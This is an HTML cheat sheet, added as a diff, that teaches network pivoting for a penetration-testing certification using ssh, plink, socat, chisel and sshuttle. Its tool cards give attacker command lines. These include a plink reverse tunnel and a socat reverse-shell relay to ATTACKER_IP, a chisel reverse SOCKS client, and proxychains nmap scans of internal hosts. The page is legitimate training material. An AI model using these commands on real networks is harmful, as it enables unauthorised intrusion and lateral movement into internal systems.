@@ -1,0 +1,246 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Pivoting Toolkit — Exam Cheat Sheet | plink · socat · chisel · sshuttle</title>
+<style>
+  :root{
+    --bg:#0b1220; --panel:#111c2e; --panel2:#0e1826; --ink:#e6edf5; --muted:#93a4bb;
+    --teal:#14b8a6; --teal-d:#0f766e; --purple:#a78bfa; --amber:#f59e0b; --red:#f87171;
+    --green:#34d399; --blue:#60a5fa; --line:#1e2d44; --code:#0a1120;
+  }
+  *{box-sizing:border-box}
+  html{scroll-behavior:smooth}
+  body{margin:0;font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,Helvetica,Arial,sans-serif;
+    background:radial-gradient(1200px 600px at 70% -10%,#14233b 0%,var(--bg) 55%);color:var(--ink);line-height:1.6;}
+  .wrap{max-width:1060px;margin:0 auto;padding:28px 18px 80px;}
+  .hero{border:1px solid var(--line);border-radius:18px;background:linear-gradient(135deg,#102235,#0c1626);
+    padding:30px 28px;position:relative;overflow:hidden;}
+  .hero:before{content:"";position:absolute;inset:0;background:
+    radial-gradient(500px 180px at 85% 0%,rgba(20,184,166,.18),transparent 70%);pointer-events:none;}
+  .tagpill{display:inline-block;font-size:12px;letter-spacing:.14em;text-transform:uppercase;
+    color:var(--teal);border:1px solid var(--teal-d);border-radius:999px;padding:4px 12px;margin-bottom:14px;}
+  h1{margin:.1em 0 .1em;font-size:29px;letter-spacing:-.02em;}
+  .sub{color:var(--muted);font-size:16px;max-width:680px;}
+  .sech{margin:34px 2px 14px;font-size:13px;letter-spacing:.14em;text-transform:uppercase;color:var(--muted);}
+
+  /* Concept + topology */
+  .concept{border:1px solid var(--line);border-radius:16px;background:var(--panel2);padding:22px;margin-top:20px;}
+  .concept p{margin:0 0 16px;color:#cdd8e8;font-size:14.5px;}
+  .topo{display:flex;align-items:stretch;gap:0;flex-wrap:wrap;}
+  .node{flex:1;min-width:140px;border:1px solid var(--line);border-radius:12px;background:var(--panel);
+    padding:14px;text-align:center;}
+  .node .ic{font-size:26px;}
+  .node .nm{font-weight:700;margin-top:6px;}
+  .node .role{font-size:11.5px;color:var(--muted);margin-top:6px;}
+  .node.owned{border-color:var(--teal-d);box-shadow:0 0 0 1px rgba(20,184,166,.25) inset;}
+  .node.owned .nm{color:var(--teal);}
+  .node.hidden{border-style:dashed;opacity:.72;}
+  .arrow{display:flex;align-items:center;justify-content:center;min-width:52px;color:var(--purple);font-size:22px;}
+  .arrow small{display:block;font-size:9.5px;color:var(--muted);text-align:center;}
+
+  /* Three tunnel types */
+  .types{display:grid;grid-template-columns:repeat(3,1fr);gap:12px;margin-top:16px;}
+  .ty{border:1px solid var(--line);border-radius:12px;background:var(--panel);padding:14px;}
+  .ty h4{margin:0 0 6px;font-size:14px;}
+  .ty.pf h4{color:var(--blue);} .ty.sx h4{color:var(--teal);} .ty.vp h4{color:var(--purple);}
+  .ty p{margin:0;color:var(--muted);font-size:12.5px;}
+  .ty .ex{margin-top:8px;font-family:ui-monospace,Menlo,Consolas,monospace;font-size:11px;color:#b9f5ea;word-break:break-all;}
+
+  /* Decision tree */
+  .tree{border:1px solid #3a3160;border-radius:14px;background:linear-gradient(135deg,#191335,#120e26);padding:8px 20px 18px;margin-top:8px;}
+  .tree h3{color:var(--purple);font-size:16px;}
+  .q{display:flex;gap:12px;align-items:flex-start;padding:10px 0;border-bottom:1px dashed #2e2850;}
+  .q:last-child{border-bottom:0;}
+  .q .ask{flex:1;color:#ded6f5;font-size:14px;}
+  .q .ans{flex:none;font-family:ui-monospace,Menlo,Consolas,monospace;font-size:13px;font-weight:700;color:#fff;background:#2a2252;border:1px solid #473a7a;border-radius:7px;padding:4px 10px;}
+
+  /* Comparison table */
+  .tbl{width:100%;border-collapse:collapse;margin-top:8px;font-size:13px;}
+  .tbl th,.tbl td{border:1px solid var(--line);padding:9px 11px;text-align:left;vertical-align:top;}
+  .tbl th{background:var(--panel);color:var(--teal);font-size:11px;letter-spacing:.06em;text-transform:uppercase;}
+  .tbl td{background:var(--panel2);color:#cdd8e8;}
+  .tbl .tool{font-weight:700;color:var(--ink);font-family:ui-monospace,Menlo,Consolas,monospace;}
+  .tblwrap{overflow-x:auto;}
+
+  /* Tool cards */
+  .tool-card{border:1px solid var(--line);border-radius:14px;background:var(--panel);margin-bottom:12px;overflow:hidden;}
+  .tool-card > button{all:unset;display:flex;align-items:center;gap:14px;width:100%;cursor:pointer;padding:15px 18px;}
+  .tool-card > button:hover{background:#13213550;}
+  .badge{flex:none;width:40px;height:40px;border-radius:10px;display:flex;align-items:center;justify-content:center;font-size:20px;}
+  .b-plink{background:#1b2d4d;} .b-socat{background:#13332e;} .b-chisel{background:#102a3d;} .b-sshuttle{background:#241a3d;}
+  .tt{flex:1;}
+  .tt .t{display:block;font-weight:700;font-size:16px;font-family:ui-monospace,Menlo,Consolas,monospace;}
+  .tt .d{display:block;color:var(--muted);font-size:13px;margin-top:2px;}
+  .caret{color:var(--muted);transition:transform .2s;font-size:14px;}
+  .tool-card.open .caret{transform:rotate(90deg);}
+  .tbody{display:none;padding:2px 18px 20px;border-top:1px solid var(--line);}
+  .tool-card.open .tbody{display:block;}
+  .tbody p{margin:14px 0 8px;color:#cdd8e8;font-size:14px;}
+  .lbl{font-size:11px;letter-spacing:.1em;text-transform:uppercase;color:var(--teal);font-weight:700;margin:14px 0 6px;}
+  pre{background:var(--code);border:1px solid var(--line);border-radius:10px;padding:12px 13px;overflow:auto;margin:0;}
+  code{font-family:ui-monospace,Menlo,Consolas,monospace;font-size:12.5px;color:#b9f5ea;}
+  .pill{display:inline-block;font-size:11px;border-radius:6px;padding:2px 8px;margin:2px 4px 2px 0;}
+  .need{background:#2a200f;color:#ffd9a8;border:1px solid #5a4420;}
+  .when{background:#0f2a1e;color:#aef0cf;border:1px solid #1d5a3e;}
+  .note{margin-top:12px;border-left:3px solid var(--teal);background:#0f2a2740;border-radius:0 8px 8px 0;padding:9px 13px;font-size:13px;color:#d7e6e3;}
+  .note.warn{border-color:var(--amber);background:#2a200f40;}
+
+  footer{margin-top:34px;text-align:center;color:var(--muted);font-size:12.5px;line-height:1.8;}
+  footer b{color:var(--teal);}
+  @media(max-width:640px){.arrow{transform:rotate(90deg);min-width:auto;padding:4px 0;}.topo,.types{flex-direction:column;grid-template-columns:1fr;}}
+</style>
+</head>
+<body>
+<div class="wrap">
+
+  <div class="hero">
+    <span class="tagpill">PNPT · Pivoting · Exam Cheat Sheet</span>
+    <h1>The Pivoting Toolkit</h1>
+    <p class="sub">Four tools, one job: reach a network you can't route to, through a box you've already owned. <b style="color:var(--teal)">plink · socat · chisel · sshuttle</b> — when to use each, and the exact syntax.</p>
+  </div>
+
+  <!-- THE CONCEPT -->
+  <div class="sech">▸ The one idea behind all of it</div>
+  <div class="concept">
+    <p><b>Pivoting = routing.</b> Your attack box can only reach the machine facing the internet. The real targets sit on a hidden internal network with <b>no route</b> to you. You own the internet-facing box (the <b>pivot</b>), and it has a foot in <i>both</i> networks — so you tunnel your traffic <b>through</b> it to reach the hidden hosts. You pivot because it's the only path, not for stealth.</p>
+    <div class="topo">
+      <div class="node"><div class="ic">🐉</div><div class="nm">Attacker</div><div class="role">Kali · your tools live here</div></div>
+      <div class="arrow">⇄<small>tunnel</small></div>
+      <div class="node owned"><div class="ic">🔓</div><div class="nm">Pivot</div><div class="role">Owned · in BOTH networks</div></div>
+      <div class="arrow">➜<small>internal only</small></div>
+      <div class="node hidden"><div class="ic">🗄️</div><div class="nm">Hidden host</div><div class="role">No route from you</div></div>
+    </div>
+
+    <div class="types">
+      <div class="ty pf"><h4>① Port forward</h4><p>Tunnel <b>one</b> service/port. Simple, surgical.</p><div class="ex">ssh -L · plink · socat</div></div>
+      <div class="ty sx"><h4>② SOCKS proxy</h4><p>Tunnel <b>everything</b>, then drive tools with <code>proxychains</code>.</p><div class="ex">ssh -D · chisel</div></div>
+      <div class="ty vp"><h4>③ VPN-like</h4><p>Transparent — tools "just work", <b>no</b> proxychains.</p><div class="ex">sshuttle</div></div>
+    </div>
+  </div>
+
+  <!-- DECISION TREE -->
+  <div class="sech">▸ Which tool? — decide in one question</div>
+  <div class="tree">
+    <h3>⚡ The fast decision</h3>
+    <div class="q"><div class="ask">Pivot is <b>Windows</b> (no native <code>ssh</code>)?</div><div class="ans">plink</div></div>
+    <div class="q"><div class="ask">Just relaying <b>one port / one shell</b>?</div><div class="ans">socat</div></div>
+    <div class="q"><div class="ask"><b>No SSH</b> to the pivot (e.g. you have a web shell)?</div><div class="ans">chisel</div></div>
+    <div class="q"><div class="ask">You <b>have SSH</b> + pivot is <b>Linux</b> with Python?</div><div class="ans">sshuttle</div></div>
+  </div>
+
+  <!-- COMPARISON TABLE -->
+  <div class="sech">▸ Side by side</div>
+  <div class="tblwrap">
+  <table class="tbl">
+    <tr><th>Tool</th><th>What it is</th><th>Runs where</th><th>Needs</th><th>proxychains?</th></tr>
+    <tr><td class="tool">plink</td><td>PuTTY's CLI SSH — SSH tunnels from Windows</td><td>Windows pivot</td><td>SSH creds to you</td><td>If <code>-D</code> dynamic</td></tr>
+    <tr><td class="tool">socat</td><td>Dumb relay / port redirector</td><td>The pivot</td><td>socat binary on pivot</td><td>No (single port)</td></tr>
+    <tr><td class="tool">chisel</td><td>Reverse SOCKS proxy over HTTP</td><td>Both ends</td><td>Transfer binary to pivot</td><td><b>Yes</b></td></tr>
+    <tr><td class="tool">sshuttle</td><td>VPN-like tunnel over SSH</td><td>Attacker only</td><td>SSH + Linux + Python on pivot</td><td><b>No</b></td></tr>
+  </table>
+  </div>
+
+  <!-- FOUNDATION: SSH tunnels -->
+  <div class="sech">▸ The foundation — native SSH tunnels</div>
+  <div class="concept">
+    <p>Everything below is built on these three. The rule: <b>"Can I SSH <i>into</i> the pivot?"</b></p>
+    <div class="lbl">The three switches</div>
+    <pre><code>ssh -L LPORT:TARGET:TPORT user@pivot   # LOCAL  — forward ONE service (you → pivot → target)
+ssh -D 9050 user@pivot                 # DYNAMIC— SOCKS proxy for EVERYTHING (feeds proxychains)
+ssh -R RPORT:TARGET:TPORT user@pivot   # REMOTE — pivot reaches BACK to you (reverse)
+#  add  -fN  = run in background, no shell</code></pre>
+    <div class="note"><b>Memory hook:</b> <b>L</b>ocal = one service · <b>D</b>ynamic = everything (proxychains) · <b>R</b>emote = reverse, target reaches back.</div>
+  </div>
+
+  <!-- TOOL CARDS -->
+  <div class="sech">▸ The four tools — tap for syntax</div>
+
+  <!-- plink -->
+  <div class="tool-card">
+    <button onclick="t(this)"><span class="badge b-plink">🪟</span><span class="tt"><span class="t">plink</span><span class="d">SSH tunnelling when the pivot is Windows</span></span><span class="caret">▶</span></button>
+    <div class="tbody">
+      <p>Windows boxes usually have <b>no <code>ssh</code> command</b>. plink is PuTTY's command-line SSH client — it does exactly what <code>ssh -L/-D/-R</code> does, but <i>from</i> Windows.</p>
+      <div><span class="pill need">Needs: SSH creds to your box</span><span class="pill when">When: pivot = Windows</span></div>
+      <div class="lbl">Reverse tunnel from a Windows pivot back to you</div>
+      <pre><code>cmd.exe /c echo y | plink.exe -ssh -l USER -pw PASS -R 9050:TARGET:3389 ATTACKER_IP</code></pre>
+      <div class="note"><code>echo y</code> auto-accepts the host-key prompt (no interactive terminal on a shell). <code>-R</code> = reverse, same as <code>ssh -R</code>.</div>
+    </div>
+  </div>
+
+  <!-- socat -->
+  <div class="tool-card">
+    <button onclick="t(this)"><span class="badge b-socat">🔀</span><span class="tt"><span class="t">socat</span><span class="d">A dumb relay — forwards one port through the pivot</span></span><span class="caret">▶</span></button>
+    <div class="tbody">
+      <p>socat ("socket cat") just <b>connects two points</b>: it listens on a port and forwards whatever arrives to another address:port. No SSH, no encryption — a plain relay.</p>
+      <div><span class="pill need">Needs: socat on the pivot</span><span class="pill when">When: relay ONE port / shell</span></div>
+      <div class="lbl">Forward a port on the pivot to an internal target</div>
+      <pre><code>socat TCP-LISTEN:8000,fork TCP:INTERNAL_IP:80
+#  anything hitting PIVOT:8000  →  relayed to INTERNAL_IP:80</code></pre>
+      <div class="lbl">Relay a reverse shell back through the pivot</div>
+      <pre><code>socat TCP-LISTEN:4444,fork TCP:ATTACKER_IP:4444</code></pre>
+      <div class="note warn"><code>fork</code> = handle more than one connection (without it, it dies after the first).</div>
+    </div>
+  </div>
+
+  <!-- chisel -->
+  <div class="tool-card">
+    <button onclick="t(this)"><span class="badge b-chisel">🧵</span><span class="tt"><span class="t">chisel</span><span class="d">Reverse SOCKS proxy over HTTP — the go-to</span></span><span class="caret">▶</span></button>
+    <div class="tbody">
+      <p>A <b>server</b> + <b>client</b> that build a SOCKS tunnel over HTTP. The usual pick because it needs <b>no SSH</b> — perfect when all you have is a web shell. The client dials <b>back</b> to you (outbound = firewall-friendly).</p>
+      <div><span class="pill need">Needs: binary on both ends</span><span class="pill when">When: no SSH to pivot</span></div>
+      <div class="lbl">1 · Server on YOUR Kali</div>
+      <pre><code>chisel server -p 9999 --reverse</code></pre>
+      <div class="lbl">2 · Client on the PIVOT (dials back, opens SOCKS)</div>
+      <pre><code>./chisel client ATTACKER_IP:9999 R:socks</code></pre>
+      <div class="lbl">3 · Point proxychains at the proxy (on Kali)</div>
+      <pre><code>/etc/proxychains.conf  →  socks5  127.0.0.1  1080</code></pre>
+      <div class="lbl">4 · Drive tools through it</div>
+      <pre><code>proxychains nmap -sT -Pn -p 80,445,3389 INTERNAL_IP</code></pre>
+      <div class="note warn"><b>The proxy IP is 127.0.0.1</b> (your Kali) — the server runs there, so the SOCKS proxy lives there. Only the <b>client</b> runs on the target.</div>
+    </div>
+  </div>
+
+  <!-- sshuttle -->
+  <div class="tool-card">
+    <button onclick="t(this)"><span class="badge b-sshuttle">🛡️</span><span class="tt"><span class="t">sshuttle</span><span class="d">VPN-like tunnel over SSH — no proxychains</span></span><span class="caret">▶</span></button>
+    <div class="tbody">
+      <p>Turns an SSH connection into a <b>VPN</b>. Once up, your tools reach the hidden network <b>directly</b> — no <code>proxychains</code> prefix. The easiest to use, but it needs real SSH access.</p>
+      <div><span class="pill need">Needs: SSH + Linux + Python on pivot</span><span class="pill when">When: you have SSH to a Linux pivot</span></div>
+      <div class="lbl">Base — reads like a sentence</div>
+      <pre><code>sshuttle -r user@pivot-ip  SUBNET/MASK
+#  e.g.  sshuttle -r pwned@172.16.20.7 172.16.0.0/16</code></pre>
+      <div class="lbl">With a key instead of a password</div>
+      <pre><code>sshuttle -r user@pivot --ssh-cmd "ssh -i priv_key" SUBNET</code></pre>
+      <div class="lbl">Auto-detect the subnet · run in background</div>
+      <pre><code>sshuttle -r user@pivot -N          # -N = read the pivot's routing table
+sshuttle -r user@pivot SUBNET &amp;    # &amp; = background it</code></pre>
+      <div class="note warn"><b>Broken Pipe fix:</b> if the pivot's own IP is inside the subnet you forward, sshuttle strangles its own SSH link. Exclude it: <code>-x PIVOT_IP</code> (don't saw the branch you sit on).</div>
+    </div>
+  </div>
+
+  <!-- proxychains scanning rule -->
+  <div class="sech">▸ Scanning through a SOCKS proxy — two mandatory flags</div>
+  <div class="concept">
+    <pre><code>proxychains nmap -sT -Pn -p 80,445,3389,5985 INTERNAL_IP</code></pre>
+    <div style="margin-top:10px">
+      <p><b><code>-sT</code></b> — TCP connect scan. A SOCKS proxy carries only <b>complete</b> TCP connections, not the raw half-open SYN of the default <code>-sS</code>.</p>
+      <p><b><code>-Pn</code></b> — skip ping. ICMP <b>can't</b> traverse SOCKS; without this, nmap marks the host "down" and skips it.</p>
+      <p><b>Short port list</b> — every port is a full tunneled connection = slow. Never <code>-p-</code> through a proxy.</p>
+    </div>
+  </div>
+
+  <footer>
+    <div><b>Pivoting Toolkit</b> · plink · socat · chisel · sshuttle · part of the PNPT-Prep study series</div>
+    <div>Built by <b>Red</b> for hands-on PNPT study · built with AI assistance</div>
+    <div>Licensed under <b>CC BY-NC 4.0</b> — free to use &amp; share with credit, not for sale · <b>No real exam content (NDA)</b> · Generic methodology only</div>
+  </footer>
+
+</div>
+<script>
+  function t(btn){btn.parentElement.classList.toggle('open');}
+  document.querySelector('.tool-card').classList.add('open');
+</script>
+</body>
+</html>
